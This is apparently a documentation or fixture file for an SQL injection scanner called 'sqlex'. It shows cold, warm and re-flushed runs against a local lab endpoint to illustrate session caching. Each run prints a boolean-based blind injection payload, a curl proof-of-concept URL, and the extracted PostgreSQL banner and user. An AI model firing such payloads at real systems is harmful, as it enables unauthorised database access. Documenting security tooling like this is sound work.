@@ -1,0 +1,52 @@
+# Cold run: --flush-session discards any stored session and re-extracts.
+$ sqlex -u "http://127.0.0.1:8000/pg/product?id=1" -t B -b --flush-session --banner --current-user
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 02789=2789
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2002789%3D2789'
+
+[INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
+[INFO] current user: 'lab'
+
+[STATS] 654 requests in 6.4s
+
+# Warm run: identical command without --flush-session.
+$ sqlex -u "http://127.0.0.1:8000/pg/product?id=1" -t B -b --banner --current-user
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 02789=2789
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2002789%3D2789'
+
+[INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
+[INFO] current user: 'lab'
+
+[STATS] 10 requests in 0.1s
+
+# Flushing again forces the cold path back.
+$ sqlex -u "http://127.0.0.1:8000/pg/product?id=1" -t B -b --flush-session --banner --current-user
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 04456=4456
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2004456%3D4456'
+
+[INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
+[INFO] current user: 'lab'
+
+[STATS] 654 requests in 6.2s
